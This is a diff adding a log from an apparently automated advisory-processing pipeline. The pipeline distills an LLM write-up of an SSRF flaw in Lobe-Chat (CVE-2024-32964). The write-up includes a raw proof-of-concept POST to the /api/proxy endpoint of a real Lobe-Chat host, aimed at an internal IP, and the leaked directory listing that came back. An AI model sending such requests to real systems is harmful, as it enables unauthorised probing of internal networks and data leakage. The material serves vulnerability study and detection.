@@ -1,0 +1,82 @@
+2026-08-09 21:38:51,676 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-mxhq-xw3g-rphc
+2026-08-09 21:38:51,677 - INFO     - Advisory ID: GHSA-mxhq-xw3g-rphc
+2026-08-09 21:38:51,677 - INFO     - Fetching via web scraping...
+2026-08-09 21:38:52,818 - INFO     - Found CVE ID(s): CVE-2024-32964
+2026-08-09 21:38:52,820 - INFO     -   Found 3 image(s) in advisory
+2026-08-09 21:38:52,820 - INFO     -   Processing image 1/3 with Gemini Vision: image
+2026-08-09 21:38:58,248 - INFO     -     ✓ Gemini Vision extracted 1731 chars
+2026-08-09 21:38:58,248 - INFO     -   Processing image 2/3 with Gemini Vision: image
+2026-08-09 21:39:04,088 - INFO     -     ✓ Gemini Vision extracted 2009 chars
+2026-08-09 21:39:04,088 - INFO     -   Processing image 3/3 with Gemini Vision: image
+2026-08-09 21:39:06,937 - INFO     -     ✓ Gemini Vision extracted 188 chars
+2026-08-09 21:39:06,937 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 21:39:07,717 - INFO     - Fetching content from URL using undetected-chromedriver: https://github.com/lobehub/lobe-chat/commit/465665a735556669ee30446c7ea9049a20cc7c37...
+2026-08-09 21:39:24,397 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 21:39:27,866 - INFO     - Distilled thought-template:
+### Vulnerability Class: Server-Side Request Forgery (SSRF) in Lobe-Chat < v0.141.2 (CVE-2024-32964, CWE-918)
+
+**Core Principle / Root Cause**: The application exposes an unauthenticated internal proxy endpoint (`/api/proxy`) that accepts and fetches arbitrary URLs provided by users without proper validation, sanitization, or access control restrictions. This allows unauthenticated external users to force the server into making outbound requests to internal or restricted network resources.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerability is triggered via the `/api/proxy` endpoint, which is designed to proxy HTTP requests on behalf of the user/application (such as retrieving plugin manifests or bypassing CORS constraints).
+- **Payload Structure**: The request body contains the target URL (e.g., `http://172.23.0.1:8000/` or `http://127.0.0.1:3210/`) pointing to internal network services or loopback interfaces.
+- **Lack of Authentication**: The endpoint permits unauthenticated requests (`without logging in`), removing barriers for external attackers to query internal components.
+- **Information Disclosure**: The response from the internal service (e.g., internal directory listing or service banners) is echoed back directly in the HTTP response of the proxy endpoint, facilitating reconnaissance and sensitive data leakage.
+
+**Detection / Verification Strategy**:
+1. Identify applications running Lobe-Chat prior to version `v0.141.2`.
+2. Send an unauthenticated HTTP `POST` request to the `/api/proxy` endpoint.
+3. Supply a known internal target IP (such as loopback `127.0.0.1` or Docker gateway addresses like `172.23.0.1`) alongside a specific test port in the raw request body.
+4. Analyze the HTTP response for signs of successful internal communication (e.g., HTTP `200 OK` status codes containing internal service directory listings, metadata services, or service headers that would otherwise be inaccessible externally).
+
+**Concrete Example Analysis**:
+An attacker sends a crafted `POST` request targeting the internal proxy handler to query an internal service residing at `172.23.0.1:8000`. 
+
+**Exploit Payload / Request Snippet**:
+```http
+POST /api/proxy HTTP/2
+Host: chat-preview.lobehub.com
+Content-Type: text/plain;charset=UTF-8
+Origin: https://chat-preview.lobehub.com
+Referer: https://chat-preview.lobehub.com/settings/agent
+
+http://172.23.0.1:8000/
+```
+
+**Corresponding Response Snippet**:
+```http
+HTTP/2 200 OK
+Server: nginx/1.25.3
+Date: Mon, 25 Mar 2024 06:35:17 GMT
+Content-Type: text/html; charset=utf-8
+
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01//EN"
+        "http://www.w3.org/TR/html4/strict.dtd">
+<html>
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <title>
+        Directory listing for /
+    </title>
+</head>
+<body>
+    <h1>
+        Directory listing for /
+    </h1>
+    <hr>
+    <ul>
+        <li>
+            <a href=".font-unix/">
+                .font-unix/
+            </a>
+        </li>
+        <li>
+            <a href=".ICE-unix/">
+                .ICE-unix/
+            </a>
+        </li>
+    </ul>
+```
+
+**Observed Outcome**: 
+Verification steps (including local test listeners and intercepting proxy analysis) confirm that the application successfully accepts the user-supplied internal URL, dispatches the request from the backend server context to the intranet resource, and faithfully returns the internal service's response payload (in this case, an internal directory listing) back to the unauthenticated client.
